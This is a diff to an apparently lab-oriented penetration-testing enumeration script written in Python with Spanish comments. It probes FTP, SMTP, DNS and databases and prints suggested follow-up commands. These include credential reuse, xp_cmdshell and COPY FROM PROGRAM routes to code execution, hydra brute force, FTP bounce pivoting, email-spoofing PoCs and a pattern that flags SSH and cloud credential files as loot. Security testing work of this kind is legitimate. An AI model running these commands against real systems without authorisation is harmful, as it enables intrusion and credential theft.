@@ -1817,7 +1817,42 @@ def _loot_reuse_cmd(user, secret, ip, is_hash=False, note="credencial saqueada")
             f"   # {note}: reutilízala aquí y en el rango (añade -d DOMINIO, o --local-auth si es cuenta local)")
 
 
-def _cred_use_cmd(np, ip, user, secret, is_hash=False, port=None, use_krb=False, domain=None, dc_host=None):
+def _mssqlclient_cmd(ip, user, secret, is_hash=False, port=None, domain=None, windows_auth=True):
+    """impacket-mssqlclient tal como se validó la credencial. Windows auth lleva '-windows-auth'
+    (y DOMINIO/ si se conoce); sin ese flag impacket hace login SQL. El hash va en '-hashes', nunca
+    como contraseña, y solo sirve con Windows auth. Puro."""
+    win = windows_auth or is_hash
+    who = (shlex.quote(domain) + "/" if (win and domain) else "") + shlex.quote(user or "")
+    if is_hash:
+        spec = f"{who}@{ip} -hashes " + (shlex.quote(_impacket_hashes(secret)) if SHOW_SECRETS else ":***")
+    else:
+        spec = f"{who}:{_url_sec(secret) or chr(39) * 2}@{ip}"
+    return (f"impacket-mssqlclient {spec}" + (" -windows-auth" if win else "")
+            + ("" if secret else " -no-pass")            # sin él la pide por teclado
+            + (f" -port {port}" if port and port != 1433 else ""))
+
+
+def _mysql_cmd(ip, user, port=None, password=True):
+    """Cliente mysql sugerido. '--skip-ssl' porque el cliente MariaDB (el de Kali) verifica el TLS
+    cuando hay contraseña y falla si el servidor no lo ofrece; sin contraseña no hace falta. Puro."""
+    return (f"mysql -h {ip}" + (f" -P {port}" if port and port != 3306 else "") + f" -u {shlex.quote(user)}"
+            + (" -p --skip-ssl" if password else ""))
+
+
+def _psql_cmd(ip, user, port=None, db="postgres"):
+    """Siempre con '-d': sin él psql entra en la base que se llame como el usuario, que no suele existir. Puro."""
+    return (f"psql -h {ip}" + (f" -p {port}" if port and port != 5432 else "") + f" -U {shlex.quote(user)}"
+            f" -d {shlex.quote(db)}")
+
+
+def _pick_port(ports, default):
+    """El puerto por defecto si está entre los detectados; si no, el primero. Puro."""
+    nums = [p["port"] for p in ports]
+    return default if (default in nums or not nums) else nums[0]
+
+
+def _cred_use_cmd(np, ip, user, secret, is_hash=False, port=None, use_krb=False, domain=None, dc_host=None,
+                  local_auth=False):
     """Comando CONCRETO para USAR una credencial VÁLIDA ya confirmada, según el protocolo `np`.
     Es el paso que quick_wins debe enseñar junto al hallazgo 'credencial válida/aportada/del
     spray', en vez de los primeros-N del pool (que mezclan pasos de otros hallazgos). Respeta
@@ -1881,20 +1916,26 @@ def _cred_use_cmd(np, ip, user, secret, is_hash=False, port=None, use_krb=False,
             return (f"impacket-mssqlclient -k {_mspec}{_mcred}" + (f" -dc-ip {ip}" if dc_host else "")
                     + (f" -port {port}" if port and port != 1433 else "")
                     + "   # Kerberos (NTLM restringido en el DC): -k pide el TGT con esta MISMA credencial (sin ella no hay ticket), usa el krb5.conf propio")
-        return f"impacket-mssqlclient {uq}:{_url_sec(secret)}@{ip}" + (f" -port {port}" if port and port != 1433 else "") + "   # -> enable_xp_cmdshell; xp_cmdshell 'whoami' (RCE si eres sysadmin)"
+        # el modo lo decide cómo validó nxc: --local-auth = login SQL; sin él, Windows auth
+        return (_mssqlclient_cmd(ip, u, secret, is_hash, port, None if local_auth else domain,
+                                 windows_auth=not local_auth)
+                + "   # -> enable_xp_cmdshell; xp_cmdshell 'whoami' (RCE si eres sysadmin)")
     if np == "mysql":
-        return f"mysql -h {ip}" + (f" -P {port}" if port and port != 3306 else "") + f" -u {uq} -p   # SHOW DATABASES; según secure_file_priv: LOAD_FILE()/INTO OUTFILE"
+        return (_mysql_cmd(ip, u, port) + "   # SHOW DATABASES; según secure_file_priv: LOAD_FILE()/INTO OUTFILE "
+                "(con el cliente de Oracle: --ssl-mode=DISABLED en vez de --skip-ssl)")
     if np in ("postgres", "postgresql"):
-        return f"psql 'host={ip} user={u}" + (f" port={port}" if port and port != 5432 else "") + "'   # \\l lista bases; si eres superuser: COPY ... FROM PROGRAM → RCE"
+        return _psql_cmd(ip, u, port) + "   # \\l lista bases; si eres superuser: COPY ... FROM PROGRAM → RCE"
     if np == "ldap":
         auth = f"-H {hv}" if is_hash else f"-p {sec}"
         krb = " -k" if use_krb else ""
         return f"nxc ldap {ip} -u {uq} {auth}{krb} --bloodhound -c All --dns-server {ip}   # recoge BloodHound con la credencial para mapear caminos a DA"
     if np in ("vnc", "telnet", "rlogin"):
-        return f"{'vncviewer' if np == 'vnc' else np} {ip}" + (f" {port}" if port else "") + "   # conecta con la credencial confirmada"
+        # vncviewer: '::' delante de un puerto TCP (con espacio o ':' sería otra cosa)
+        _to = f"vncviewer {ip}" + (f"::{port}" if port else "") if np == "vnc" else f"{np} {ip}" + (f" {port}" if port else "")
+        return _to + "   # conecta con la credencial confirmada"
     # genérico (protocolo sin forma dedicada): deja claro el par y el servicio
     auth = f"-H {hv}" if is_hash else f"-p {sec}"
-    _gkrb = " -k" if use_krb else ""
+    _gkrb = (" -k" if use_krb else "") + (" --local-auth" if local_auth and np in _NXC_LOCAL_AUTH_PROTOS else "")
     return f"nxc {np} {ip} -u {uq} {auth}{_gkrb} --continue-on-success   # credencial confirmada: úsala/enumera por {np.upper()}"
 
 
@@ -3986,6 +4027,8 @@ def classify(p):
         return "pop3"
     if n == "snmp" or port == 161:
         return "snmp"
+    if n == "isakmp":
+        return "ike"
     if n == "mysql" or port == 3306:
         return "mysql"
     if port == 1433 or (n.startswith("ms-sql") and n != "ms-sql-m"):
@@ -4116,16 +4159,17 @@ def _ftp_text(s):
         return s, "utf-8"
 
 
-def _ftp_modcopy(ip, port):
+def _ftp_modcopy(ip, port, tls=""):
     """Prueba de SOLO LECTURA si ProFTPD tiene mod_copy activo (CVE-2015-3306): el comando
     'SITE CPFR <ruta>' devuelve 350 si el módulo está cargado (prepara una copia), y ahí nos
     paramos — NUNCA se envía 'SITE CPTO', así que no se escribe nada en el objetivo. mod_copy
     permite copiar ficheros arbitrarios SIN autenticación (lectura y escritura) → RCE (CVSS 10,
     CISA KEV). Un servidor sin mod_copy responde 500 ('SITE CPFR not understood') → error_perm,
-    que se traga como «no vulnerable». Devuelve la respuesta 350 si parece vulnerable, o None."""
+    que se traga como «no vulnerable». Devuelve la respuesta 350 si parece vulnerable, o None.
+    `tls`: "", "auth" o "implicit" (ver fp_ftp)."""
     import ftplib
     try:
-        f = ftplib.FTP()
+        f = _ftp_tls_client(tls == "implicit") if tls else ftplib.FTP()
         f.encoding = "latin-1"                          # ver fp_ftp
         f.connect(ip, port, timeout=10)
         try:
@@ -4177,19 +4221,70 @@ def _ftp_list_entry(line):
     return name, line[0] == "d"
 
 
+def _loot_name(name):
+    """¿Interesa por su nombre? Lo de _SMB_LOOT_RE y lo oculto de un directorio personal. Puro."""
+    return bool(_SMB_LOOT_RE.search(name) or re.search(
+        r"(?:^|/)(?:\.(?:ssh|aws|kube|gnupg|netrc|pgpass|my\.cnf|git-credentials|\w+_history)|authorized_keys)/?$", name))
+
+
+# Rechazo que pide cifrar (vsftpd «must use encryption», ProFTPD «SSL/TLS required», «503 Use AUTH first»)
+_FTP_TLS_RE = re.compile(r"\b(?:TLS|SSL|AUTH)\b|encrypt|secure connection", re.I)
+
+
+def _ftp_tls_client(implicit=False):
+    """FTP_TLS sin verificar certificado (en un lab son autofirmados). `implicit`: cifrado desde el primer
+    byte (990); si no, AUTH TLS. El canal de datos reutiliza la sesión TLS: vsftpd lo exige por defecto."""
+    import ftplib
+    import ssl
+
+    class _Tls(ftplib.FTP_TLS):
+        def connect(self, host="", port=0, timeout=-999, source_address=None):
+            if not implicit:
+                return super().connect(host, port, timeout)
+            self.host, self.port, self.timeout = host, port, timeout
+            raw = socket.create_connection((host, port), timeout)
+            self.af = raw.family
+            self.sock = self.context.wrap_socket(raw)
+            self.file = self.sock.makefile("r", encoding=self.encoding)
+            self.welcome = self.getresp()
+            return self.welcome
+
+        def ntransfercmd(self, cmd, rest=None):
+            conn, size = ftplib.FTP.ntransfercmd(self, cmd, rest)
+            return self.context.wrap_socket(conn, session=getattr(self.sock, "session", None)), size
+
+    ctx = ssl.create_default_context()
+    ctx.check_hostname = False
+    ctx.verify_mode = ssl.CERT_NONE
+    return _Tls(context=ctx)
+
+
 def fp_ftp(ip, ports, services, host, deep):
     import ftplib
     import urllib.parse
     res = _fp("ftp", "FTP", [p["port"] for p in ports])
+    unchecked = {}                                # puerto → hueco, salvo que ftp-anon de nmap lo aclare
     for p in ports:
         port = p["port"]
         last_err = None
-        for _attempt in (1, 2):                   # el saludo 220 a veces tarda → un reintento
+        # "" en claro · "implicit" FTPS desde el primer byte · "auth" AUTH TLS (si el servidor lo exige)
+        tls = "implicit" if port == 990 or p.get("tunnel") == "ssl" else ""
+        banner_done = False
+        tries = 0
+        while tries < 2:                          # el saludo 220 a veces tarda → un reintento
+            tries += 1
             try:
-                f = ftplib.FTP()
+                f = _ftp_tls_client(tls == "implicit") if tls else ftplib.FTP()
                 f.encoding = "latin-1"            # no falla con ningún byte: un nombre no UTF-8 reventaba todo el footprint
                 f.connect(ip, port, timeout=12)
                 welcome = _ftp_text(f.getwelcome() or "")[0]
+                if not banner_done:
+                    banner_done = True
+                    # A#4: cruza el banner (ProFTPD/vsftpd/CoreFTP…) con _VERSION_CVES, entre o no el anónimo
+                    for _hit in _banner_cves(welcome):
+                        res["findings"].append((_hit["severity"],
+                            f"FTP {port}: {_hit['desc']} — {_hit['cve']} (versión {_hit['version']}){_hit['cvss']}"))
+                        res["next"].append(f"{_hit['cmd']}   # CVE {_hit['cve']}")
                 f.login("anonymous", "anonymous@palantir")   # login anónimo estándar
                 try:
                     f.set_pasv(True)              # pasivo por defecto: evita cuelgues del canal de datos
@@ -4198,48 +4293,72 @@ def fp_ftp(ip, ports, services, host, deep):
                 listing = []
                 _list_failed = False
                 try:
-                    f.retrlines("LIST", listing.append)
+                    if tls:
+                        f.prot_p()                # canal de datos también cifrado
+                    try:
+                        f.retrlines("LIST -a", listing.append)     # con ocultos (.ssh…)
+                    except (ftplib.error_perm, ftplib.error_temp):
+                        listing.clear()
+                    if not listing:               # servidores que no entienden '-a'
+                        f.retrlines("LIST", listing.append)
                 except (ftplib.Error, OSError, EOFError) as _swallowed:
                     # canal de datos PASV rechazado/filtrado (OSError) o 4xx/5xx: el login anónimo YA entró
-                    _list_failed = True
-                    _dbg('FTP: el LIST falló — listado vacío', _swallowed)
+                    _list_failed = not listing    # con TLS puede fallar solo el cierre, ya con las líneas leídas
+                    _dbg('FTP: el LIST falló', _swallowed)
                 try:
                     f.quit()
                 except (ftplib.Error, OSError, EOFError):
                     f.close()
                 rows = [_ftp_text(ln) for ln in listing]
+                rows = [r for r in rows if _ftp_list_entry(r[0])[0] not in ("", ".", "..")]
                 body = (welcome + "\n" + "\n".join(ln for ln, _enc in rows)).strip()
-                _step(res, f"ftplib: login anonymous@{ip}:{port} + LIST", True, body)
-                res["findings"].append(("alta", f"FTP {port}: login anónimo permitido " +
+                _via = " por TLS" if tls else ""
+                _scheme = "ftps" if tls == "implicit" else "ftp"
+                _step(res, f"ftplib: login anonymous@{ip}:{port}{_via} + LIST -a", True, body)
+                res["findings"].append(("alta", f"FTP {port}: login anónimo permitido{_via} " +
                                         ("(el LIST falló: canal de datos no disponible, listado no comprobado)"
-                                         if _list_failed else f"({len(listing)} entradas listadas)")))
-                # A#4: cruza el banner de bienvenida (ProFTPD/vsftpd/CoreFTP…) con _VERSION_CVES
-                for _hit in _banner_cves(welcome):
-                    res["findings"].append((_hit["severity"],
-                        f"FTP {port}: {_hit['desc']} — {_hit['cve']} (versión {_hit['version']}){_hit['cvss']}"))
-                    res["next"].append(f"{_hit['cmd']}   # CVE {_hit['cve']}")
+                                         if _list_failed else f"({len(rows)} entradas listadas)")))
                 for ln, enc in rows:              # botín en el listado anónimo
                     name, is_dir = _ftp_list_entry(ln)
                     base = name.rstrip("/").rsplit("/", 1)[-1]
-                    if base in ("", ".", "..") or not _SMB_LOOT_RE.search(name):
+                    if base in ("", ".", "..") or not _loot_name(name):
                         continue
                     _ftpf_f = f"FTP {port}: {'directorio' if is_dir else 'fichero'} interesante — {sanitize(name)}"
                     res["findings"].append(("alta", _ftpf_f))
                     # el nombre lo pone el SERVIDOR: URL codificada y citada; './' evita que un '-x' sea opción
-                    url = f"ftp://anonymous:anonymous@{ip}:{port}/{urllib.parse.quote(name, encoding=enc)}"
+                    url = f"{_scheme}://anonymous:anonymous@{ip}:{port}/{urllib.parse.quote(name, encoding=enc)}"
                     local = shlex.quote("./" + sanitize(base))
                     _attach_cmd(res, _ftpf_f, [
+                        f"curl -k --ssl-reqd {shlex.quote(url + '/')}   # lista este directorio por TLS" if is_dir else
+                        f"curl -k --ssl-reqd -o {local} {shlex.quote(url)} && cat {local}   # descarga y lee por TLS"
+                    ] if tls else [
                         f"wget -r {shlex.quote(url + '/')}   # descarga este directorio interesante" if is_dir else
                         f"wget -O {local} {shlex.quote(url)} && cat {local}   # descarga y lee este fichero interesante"])
-                res["next"] += [
-                    f"wget -m --no-passive ftp://anonymous:anonymous@{ip}:{port}   # espejo recursivo",
-                    f"ftp {ip} {port}  →  'put testupload.txt'   # ¿se puede escribir?",
-                ]
+                if tls:
+                    _lftp = "lftp -u anonymous,anonymous -e 'set ftp:ssl-force true; set ssl:verify-certificate no; "
+                    res["next"] += [
+                        f"{_lftp}mirror; quit' {_scheme}://{ip}:{port}   # espejo recursivo por TLS",
+                        f"{_lftp}put testupload.txt; quit' {_scheme}://{ip}:{port}   # ¿se puede escribir?"]
+                else:
+                    res["next"] += [
+                        f"wget -m --no-passive ftp://anonymous:anonymous@{ip}:{port}   # espejo recursivo",
+                        f"ftp {ip} {port}  →  'put testupload.txt'   # ¿se puede escribir?",
+                    ]
                 last_err = None
                 break
-            except ftplib.error_perm as e:
-                _step(res, f"ftplib: login anonymous@{ip}:{port}", False, f"anónimo denegado: {_ftp_text(str(e))[0]}")
-                res["next"].append(f"hydra -L users.txt -P /usr/share/wordlists/rockyou.txt ftp://{ip}:{port}")
+            except (ftplib.error_perm, ftplib.error_temp) as e:
+                if not tls and _FTP_TLS_RE.search(str(e)):
+                    _step(res, f"ftplib: login anonymous@{ip}:{port}", False, f"el servidor exige TLS: {_ftp_text(str(e))[0]}")
+                    tls, tries, last_err = "auth", 0, None
+                    continue
+                if isinstance(e, ftplib.error_temp):
+                    last_err = e
+                    continue
+                _step(res, f"ftplib: login anonymous@{ip}:{port}" + (" por TLS" if tls else ""), False,
+                      f"anónimo denegado: {_ftp_text(str(e))[0]}")
+                # en hydra 'ftps' es AUTH TLS; el cifrado implícito va con -S
+                res["next"].append("hydra " + ("-S " if tls == "implicit" else "") + "-L users.txt -P /usr/share/wordlists/"
+                                   f"rockyou.txt {'ftps' if tls == 'auth' else 'ftp'}://{ip}:{port}")
                 last_err = None
                 break                             # anónimo denegado: no tiene sentido reintentar
             except (OSError, EOFError, ftplib.Error) as e:
@@ -4248,8 +4367,10 @@ def fp_ftp(ip, ports, services, host, deep):
             _step(res, f"ftplib: conectar {ip}:{port}", False,
                   f"error de conexión tras 2 intentos: {last_err}  "
                   f"(OJO: si la Fase 5c 'nxc ftp' sí entra, el FTP está vivo — habrá tardado el saludo o choca el modo activo/pasivo)")
+            unchecked[port] = (f"FTP {port}: login anónimo sin comprobar ("
+                               + ("la conexión TLS falló" if tls else "sin conexión") + ").")
         # mod_copy (ProFTPD, CVE-2015-3306): 'SITE CPFR' → 350 = módulo activo. Read-only (nunca CPTO).
-        mc = _ftp_modcopy(ip, port)
+        mc = _ftp_modcopy(ip, port, tls)
         if mc:
             _step(res, f"ftplib: SITE CPFR /etc/hostname @{ip}:{port}", True, mc,
                   note="mod_copy: 'SITE CPFR' aceptado (350) → módulo de copia arbitraria activo (no se envió CPTO, no se escribió nada)")
@@ -4262,6 +4383,12 @@ def fp_ftp(ip, ports, services, host, deep):
             ]
     for lbl, txt in _nse_for(services, host, ("ftp-",)):
         _step(res, f"nmap {lbl}", True, txt, note="lo que ya sacó nmap con sus scripts NSE para este servicio")
+        if "ftp-anon" in lbl and "Anonymous FTP login allowed" in txt:
+            _lm = re.search(r"\((\d+)/", lbl)
+            aport = int(_lm.group(1)) if _lm else (ports[0]["port"] if ports else 21)
+            unchecked.pop(aport, None)
+            if not any(t.startswith(f"FTP {aport}: login anónimo permitido") for _s, t in res["findings"]):
+                res["findings"].append(("alta", f"FTP {aport}: login anónimo permitido (según nmap ftp-anon)"))
         if "bounce" in lbl and re.search(r"bounce working|succeeded", txt, re.I):
             bport = ports[0]["port"] if ports else 21
             _bounce_txt = (
@@ -4270,6 +4397,8 @@ def fp_ftp(ip, ports, services, host, deep):
             res["findings"].append(("alta", _bounce_txt))
             _attach_cmd(res, _bounce_txt, [
                 f"nmap -Pn -b anonymous:anonymous@{ip}:{bport} <IP-interna>   # escaneo/pivot por FTP bounce a la red interna"])
+    for gap in unchecked.values():
+        _add_gap(res, gap)
     return res
 
 
@@ -5685,7 +5814,7 @@ def _parse_gpos(out):
     return gpos
 
 
-def nxc_auth(nxc, proto, ip, res):
+def nxc_auth(nxc, proto, ip, res, port=None):
     """Fallback de credenciales por defecto: prueba null → guest → Administrator
     (todas con contraseña vacía) contra un protocolo de nxc y devuelve (user, label)
     de la primera que abre sesión, o None. Registra cada intento como paso del
@@ -5698,6 +5827,8 @@ def nxc_auth(nxc, proto, ip, res):
     identidad null/guest/Administrator probada)."""
     ldap_signing_done = False
     ldap_tried = False
+    # sin --port nxc prueba su puerto por defecto, no el detectado
+    _pp = ["--port", str(port)] if port and port != _NXC_DEFAULT_PORT.get(proto) else []
     def _ldap_signing_wrapup():
         # Se ejecuta en CUALQUIER salida de la función (incluida una temprana por Pwn3d!/sesión
         # válida): si se probó LDAP y nunca se logró leer signing NI channel binding del banner
@@ -5708,9 +5839,9 @@ def nxc_auth(nxc, proto, ip, res):
                 "— no asumas que está forzado"))
     try:
         for user, lbl in NXC_ANON_IDS:
-            rc, out = run_capture([nxc, proto, ip, "-u", user, "-p", ""], timeout=40)
+            rc, out = run_capture([nxc, proto, ip, "-u", user, "-p", ""] + _pp, timeout=40)
             ok = _nxc_ok(out)
-            _step(res, f"{nxc} {proto} {ip} -u '{user}' -p ''", ok, out,
+            _step(res, f"{nxc} {proto} {ip} -u '{user}' -p ''" + "".join(" " + x for x in _pp), ok, out,
                   note=f"probar si {lbl} abre sesión por {proto.upper()} sin contraseña (credencial por defecto, 1 intento)")
             if proto == "ldap":
                 ldap_tried = True
@@ -7631,12 +7762,14 @@ def _dns_axfr_against(res, dom, server, domains):
         # bug reportado contra HTB Forest, mismo run_capture sin quiet).
         rcs, so = run_capture(["dig", "+short", "+tries=1", "+time=3", "soa", cand, f"@{server}"], timeout=8, quiet=True)
         so = so.strip()
-        if rcs != 0 or not so or ";;" in so:
+        # solo una SOA ('mname rname y 5 números'): de un CNAME, +short da primero el destino
+        if rcs != 0 or ";;" in so or not re.fullmatch(r"\S+ \S+(?: \d+){5}", so.split("\n")[0].strip()):
             continue   # NXDOMAIN / sin SOA en ANSWER / error → no es apex de zona delegada
         subzones.append(cand)
         rca, ao = run_capture(["dig", "axfr", cand, f"@{server}"], timeout=20)
         arecs = _dns_zone_records(ao)
-        aok = rca == 0 and len(arecs) >= 1 and "Transfer failed" not in ao
+        soas = [r for r in arecs if re.search(r"\sSOA\s", r)]
+        aok = rca == 0 and bool(soas) and len(soas) < len(arecs) and "Transfer failed" not in ao
         _step(res, f"dig axfr {cand} @{server}", aok, ao, note="AXFR de subzona delegada")
         if aok:
             zones_ok.append((cand, arecs))
@@ -7756,14 +7889,15 @@ def _parse_ns_records(out):
                   if l.strip() and not l.lstrip().startswith(";")})
 
 
-def fp_dns_nameservers(domains, extra_domain, dc_ip=None):
+def fp_dns_nameservers(domains, extra_domain, dc_ip=None, dns_open=False):
     """DNS del dominio contra sus NAME SERVERS REALES — no el IP que se esté escaneando.
     fp_dns (arriba) solo se dispara si el 53 está abierto en el objetivo escaneado, pero en
     la mayoría de labs (HTB/CPTS incluidos) el host que resuelve el dominio es un web/DC
     cualquiera y los NS (ns1-3.<dominio>) son máquinas APARTE que ni se escanean si no se
     piden a mano — sin esto, `dig`/AXFR nunca se intentaba contra el servidor que de verdad
     manda la zona. `dig NS` usa el resolutor del sistema (no toca al objetivo); el AXFR que
-    sigue sí golpea cada NS encontrado, que es el propio dominio en scope, no un tercero."""
+    sigue sí golpea cada NS encontrado, que es el propio dominio en scope, no un tercero.
+    `dns_open`: el objetivo tiene el 53 abierto, así que del AXFR contra él ya se ocupa fp_dns."""
     res = _fp("dns_ns", "DNS (name servers del dominio)", [])
     if not have("dig"):
         res["missing"].append("dig (dnsutils)")
@@ -7784,12 +7918,19 @@ def fp_dns_nameservers(domains, extra_domain, dc_ip=None):
             nss = _parse_ns_records(out_dc) if rc_dc == 0 else []
             _step(res, f"dig NS {dom} @{dc_ip} +short", bool(nss), out_dc,
                   note="name servers del dominio preguntando al objetivo escaneado (el resolutor del sistema no lo conocía)")
+            server = dc_ip if nss else None
+        else:
+            server = None
         if not nss:
             res["next"].append(f"dig NS {dom} @<DC>   # sin NS resueltos (¿dominio interno/solo-VPN? pregunta al DC)")
             continue
         res["findings"].append(("info", f"Name servers de {dom}: {', '.join(nss)}"))
-        rc2, out2 = run_capture(["dig", dom, "TXT", "+short"], timeout=15)
-        _step(res, f"dig {dom} TXT +short", rc2 == 0 and bool(out2.strip()), out2,
+        # TXT/MX/_dmarc al MISMO servidor que contestó el NS: otro no conoce la zona y "vacío"
+        # se leería como "no existe el registro"
+        at = [f"@{server}"] if server else []
+        atx = f" @{server}" if server else ""
+        rc2, out2 = run_capture(["dig", dom, "TXT"] + at + ["+short"], timeout=15)
+        _step(res, f"dig {dom} TXT{atx} +short", rc2 == 0 and bool(out2.strip()), out2,
               note="SPF/DMARC/verificaciones de terceros — infraestructura de correo y proveedores externos")
         for tv in [l.strip().strip('"') for l in out2.splitlines() if l.strip() and not l.lstrip().startswith(";")]:
             res["findings"].append(("info", f"TXT {dom}: {tv}"))
@@ -7814,9 +7955,9 @@ def fp_dns_nameservers(domains, extra_domain, dc_ip=None):
                     res["findings"].append(("info",
                         f"SPF de {dom}: includes no mapeados (quizá infra propia) — {', '.join(_unk[:6])}"))
         # A#20 MX classifier
-        rc3, out3 = run_capture(["dig", "MX", dom, "+short"], timeout=15)
+        rc3, out3 = run_capture(["dig", "MX", dom] + at + ["+short"], timeout=15)
         _mxh = [l.split()[-1].rstrip(".").lower() for l in (out3 or "").splitlines()
-                if l.strip() and not l.lstrip().startswith(";") and l.split() and l.split()[-1]]
+                if l.strip() and not l.lstrip().startswith(";") and l.split()[-1] != "."]   # '0 .' = sin correo
         if _mxh:
             _cls = _classify_mx(_mxh)
             res["findings"].append(("info",
@@ -7824,25 +7965,40 @@ def fp_dns_nameservers(domains, extra_domain, dc_ip=None):
             res["next"] += _mail_stack_tips(_cls)
         # W10 DMARC (spoofability): _dmarc.<dom> TXT → p=none o ausente = dominio SPOOFEABLE (sin
         # política anti-suplantación efectiva). Solo LECTURA de un TXT; la PoC (swaks) es sugerencia.
-        rc4, out4 = run_capture(["dig", f"_dmarc.{dom}", "TXT", "+short"], timeout=15)
+        rc4, out4 = run_capture(["dig", f"_dmarc.{dom}", "TXT"] + at + ["+short"], timeout=15)
         _dmarc_txt = " ".join(l.strip().strip('"') for l in (out4 or "").splitlines()
                               if l.strip() and not l.lstrip().startswith(";"))
-        _step(res, f"dig _dmarc.{dom} TXT +short", bool(_dmarc_txt), out4 or "(sin registro DMARC)",
+        _answered = rc4 == 0 and "no servers could be reached" not in (out4 or "")
+        _step(res, f"dig _dmarc.{dom} TXT{atx} +short", bool(_dmarc_txt),
+              out4 or ("(sin registro DMARC)" if _answered else "(sin respuesta)"),
               note="política DMARC — p=none o ausente deja el dominio spoofeable (phishing con remitente del propio cliente)")
-        _dv = _dmarc_verdict(_dmarc_txt)
+        if not _answered:
+            _add_gap(res, f"DMARC de {dom} sin comprobar: el DNS no contestó a la consulta de _dmarc.")
+        _dv = _dmarc_verdict(_dmarc_txt) if _answered else None
         if _dv:
-            res["findings"].append((_dv[0], f"{dom}: {_dv[1]}"))
-            if _dv[0] == "media":   # spoofeable → PoC swaks CONCRETA con el MX real si lo tenemos
-                _mx_srv = _mxh[0] if _mxh else f"mail.{dom}"
+            # un dominio de laboratorio no recibe correo de fuera: ahí es solo un dato
+            _lab = re.search(r"\.(?:htb|thm|vl|lab|test)$", dom)
+            res["findings"].append(("info" if _lab else _dv[0], f"{dom}: {_dv[1]}"))
+            if _dv[0] == "media" and _mxh:   # PoC swaks solo con un MX real
+                _mx_srv = _mxh[0]
                 res["next"].append(
                     f"swaks --to victima@{dom} --from ceo@{dom} --server {_mx_srv} --header 'Subject: aviso' "
                     f"--body 'PoC DMARC autorizada'   # {dom} spoofeable: envía correo como el propio dominio (autorizado)")
+        targets_ns = nss
+        if server:      # el resolutor del sistema tampoco resolvería el nombre de cada NS
+            targets_ns = []
+            for ns in nss:
+                _rca, _a = run_capture(["dig", "+short", "a", ns, f"@{server}"], timeout=10, quiet=True)
+                ips = _dig_a_ips(_a) if _rca == 0 else []
+                if not (dns_open and dc_ip in ips):
+                    targets_ns.append(ips[0] if ips else ns)
+            targets_ns = list(dict.fromkeys(targets_ns))
         any_axfr = False
-        for ns in nss:
+        for ns in targets_ns:
             if _dns_axfr_against(res, dom, ns, domains):
                 any_axfr = True
-        if not any_axfr:
-            res["next"].append(f"dig axfr {dom} @{nss[0]}   # repite a mano (REFUSED es lo normal; algún NS secundario mal configurado SÍ transfiere)")
+        if targets_ns and not any_axfr:
+            res["next"].append(f"dig axfr {dom} @{targets_ns[0]}   # repite a mano (REFUSED es lo normal; algún NS secundario mal configurado SÍ transfiere)")
     return res
 
 
@@ -8021,7 +8177,13 @@ def fp_subdomains_active(ip, domains, extra_domain, wordlist, no_vhost_fuzz=Fals
     7 (un scope de bug bounty con subdominios tasados quiere saltarse las dos a la vez, no solo
     una) — mismo criterio que ya documenta esa flag."""
     res = _fp("subdomains_active", "Subdominios (DNS activo)", [])
-    if no_vhost_fuzz or not have("dig") or not Path(wordlist).is_file():
+    if no_vhost_fuzz:
+        return res
+    if not have("dig"):
+        res["missing"].append("dig (dnsutils)")
+        return res
+    if not Path(wordlist).is_file():
+        res["missing"].append(f"wordlist de subdominios ({wordlist})")
         return res
     targets = sorted({base_domain(d) for d in
                       (([extra_domain] if extra_domain else []) + list(domains))})
@@ -8128,6 +8290,31 @@ def _smtp_auth_no_starttls(features, port):
     return "auth" in f and "starttls" not in f and port != 465
 
 
+def _smtp_accepts_any(ip, port, dom):
+    """¿Acepta RCPT a dos direcciones inventadas? Entonces RCPT no distingue usuarios. No manda
+    ningún mensaje (no hay DATA). False si no se pudo sondear."""
+    import secrets
+    import smtplib
+    srv = None
+    try:
+        srv = smtplib.SMTP(timeout=8)
+        srv.connect(ip, port)
+        srv.ehlo("palantir")
+        if srv.mail("palantir@example.com")[0] != 250:
+            return False
+        codes = [srv.rcpt(f"{secrets.token_hex(8)}@{dom}")[0] for _ in range(2)]
+        return all(c in (250, 251) for c in codes)
+    except Exception as _swallowed:          # sin sonda se sigue como siempre
+        _dbg('SMTP: no pude sondear con usuarios inventados', _swallowed)
+        return False
+    finally:
+        if srv is not None:
+            try:
+                srv.close()
+            except Exception as _swallowed:
+                _dbg('SMTP: no pude cerrar la sonda', _swallowed)
+
+
 def fp_smtp(ip, ports, services, host, deep, domains=(), extra_domain=None):
     import smtplib
     res = _fp("smtp", "SMTP", [p["port"] for p in ports])
@@ -8197,6 +8384,10 @@ def fp_smtp(ip, ports, services, host, deep, domains=(), extra_domain=None):
         if not sue:
             res["missing"].append("smtp-user-enum")
             res["next"].append(f"smtp-user-enum -M RCPT -m 10 -U {SMTP_USERLIST} -D {dom} -t {ip}   # enum de usuarios por RCPT (names.txt de seclists)")
+        elif (Path(SMTP_USERLIST).is_file()
+              and _smtp_accepts_any(ip, _pick_port(ports, 25), dom)):
+            res["findings"].append(("info", f"SMTP: acepta cualquier destinatario de {dom} — RCPT no sirve para "
+                                    "enumerar usuarios (no se ha lanzado smtp-user-enum)"))
         elif Path(SMTP_USERLIST).is_file():
             eport = 25 if any(p["port"] == 25 for p in ports) else ports[0]["port"]
             cmd = [sue, "-M", "RCPT", "-m", "10", "-U", SMTP_USERLIST, "-D", dom, "-t", ip]
@@ -8204,8 +8395,15 @@ def fp_smtp(ip, ports, services, host, deep, domains=(), extra_domain=None):
                 cmd += ["-p", str(eport)]
             rc, out = run_capture(cmd, timeout=600)   # names.txt (~10k) a -m 10 necesita margen; si peta, se usa la salida parcial
             users = _parse_smtp_user_enum(out)
+            with open(SMTP_USERLIST, encoding="utf-8", errors="replace") as _ul:
+                _total = sum(1 for _l in _ul)
+            _bogus = len(users) if len(users) > max(20, 0.3 * _total) else 0
             _step(res, f"smtp-user-enum -M RCPT -D {dom} ({len(users)} válido/s)", bool(users), out,
                   note="enum de usuarios SMTP por RCPT (names.txt de seclists; un 0 con ritmo alto no es concluyente)")
+            if _bogus:     # segunda red del catch-all: nadie tiene un tercio de names.txt
+                res["findings"].append(("info", f"SMTP: RCPT aceptó {_bogus} de {_total} nombres — no es una "
+                                        "enumeración fiable; descartados"))
+                users = []
             if users:
                 full = [f"{u}@{dom}" for u in users]   # el login POP3/IMAP es el EMAIL COMPLETO, no el usuario pelado
                 more = f" (+{len(users) - 10})" if len(users) > 10 else ""
@@ -8222,6 +8420,9 @@ def fp_smtp(ip, ports, services, host, deep, domains=(), extra_domain=None):
                         _merge_extra_identities(str(_base), users, label=f"smtp@{ip}")
                 except (OSError, AttributeError) as _swallowed:
                     _dbg('no pude calcular la carpeta base de resultados', _swallowed)
+        else:
